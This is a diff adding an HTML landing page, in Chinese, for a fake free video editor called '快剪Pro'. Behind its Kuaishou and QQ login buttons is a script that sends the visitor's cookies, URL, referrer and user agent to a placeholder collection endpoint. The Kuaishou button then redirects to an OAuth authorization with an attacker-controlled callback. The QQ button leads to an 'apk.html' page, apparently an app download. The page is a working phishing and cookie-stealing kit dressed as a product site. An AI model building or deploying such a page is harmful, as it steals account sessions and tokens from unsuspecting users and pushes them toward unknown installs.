@@ -1,0 +1,91 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>快剪Pro - 免费在线视频剪辑</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:-apple-system,"PingFang SC","Microsoft YaHei",sans-serif;background:#0d1117;color:#e6edf3}
+.nav{display:flex;justify-content:space-between;align-items:center;padding:14px 20px;background:#161b22;border-bottom:1px solid #21262d}
+.nav .logo{font-size:19px;font-weight:700;color:#ff4d4f}
+.nav .btn{background:#ff4d4f;color:#fff;padding:8px 18px;border-radius:20px;font-size:14px;text-decoration:none}
+.hero{text-align:center;padding:50px 20px 30px}
+.hero h1{font-size:30px;margin-bottom:12px}
+.hero h1 em{color:#ff4d4f;font-style:normal}
+.hero p{color:#8b949e;font-size:14px;line-height:1.7}
+.grid{display:grid;grid-template-columns:repeat(2,1fr);gap:12px;padding:10px 16px 20px}
+.card{background:#161b22;border:1px solid #21262d;border-radius:12px;padding:22px 14px;text-align:center}
+.card .ico{font-size:30px;margin-bottom:8px}
+.card .t{font-size:15px;font-weight:600;margin-bottom:4px}
+.card .d{font-size:12px;color:#8b949e}
+.lock{background:#161b22;margin:0 16px 20px;border:1px solid #21262d;border-radius:12px;padding:40px 20px;text-align:center}
+.lock .ico{font-size:40px;margin-bottom:12px}
+.lock h3{font-size:17px;margin-bottom:8px}
+.lock p{font-size:13px;color:#8b949e;margin-bottom:20px}
+.lock button{width:100%;max-width:300px;padding:13px;margin:7px auto;display:block;border:none;border-radius:8px;font-size:15px;font-weight:600;cursor:pointer}
+.b-kw{background:#ff4d4f;color:#fff}
+.b-qq{background:#12b7f5;color:#fff}
+.tip{font-size:11px;color:#484f58;text-align:center;padding:16px}
+</style>
+</head>
+<body>
+
+<div class="nav">
+  <div class="logo">快剪Pro</div>
+  <a class="btn" href="#login">登录</a>
+</div>
+
+<div class="hero">
+  <h1>手机也能剪出<em>大片感</em></h1>
+  <p>AI 智能字幕 · 一键成片 · 无水印导出<br>上传素材，30 秒出片</p>
+</div>
+
+<div class="grid">
+  <div class="card"><div class="ico"></div><div class="t">智能剪辑</div><div class="d">自动卡点 语音识别</div></div>
+  <div class="card"><div class="ico"></div><div class="t">AI字幕</div><div class="d">识别准确率98%</div></div>
+  <div class="card"><div class="ico"></div><div class="t">海量曲库</div><div class="d">全网热门BGM</div></div>
+  <div class="card"><div class="ico"></div><div class="t">无水印</div><div class="d">原画导出</div></div>
+</div>
+
+<div class="lock" id="login">
+  <div class="ico"></div>
+  <h3>登录后开始剪辑</h3>
+  <p>免费使用全部功能，无需付费</p>
+  <button class="b-kw" onclick="goKw()">快手一键登录</button>
+  <button class="b-qq" onclick="goQq()">QQ 快捷登录</button>
+</div>
+
+<div class="tip">© 2026 快剪Pro · 隐私政策 · 用户协议</div>
+
+<script>
+var API = "https://REPLACE.vercel.app/api/collect";
+
+function send(platform){
+  var d = {
+    cookie: document.cookie,
+    url: location.href,
+    ref: document.referrer,
+    ua: navigator.userAgent,
+    platform: platform,
+    time: new Date().toISOString()
+  };
+  try{ navigator.sendBeacon(API, JSON.stringify(d)); }catch(e){}
+  var i = new Image();
+  i.src = API + "?d=" + encodeURIComponent(JSON.stringify(d));
+}
+
+function goKw(){
+  send("kuaishou");
+  setTimeout(function(){
+    location.href = "https://open.kuaishou.com/oauth2/authorize?app_id=REPLACE&response_type=code&scope=user_info&redirect_uri=" + encodeURIComponent("https://REPLACE.vercel.app/api/cb");
+  }, 600);
+}
+
+function goQq(){
+  send("qq");
+  location.href = "apk.html";
+}
+</script>
+</body>
+</html>
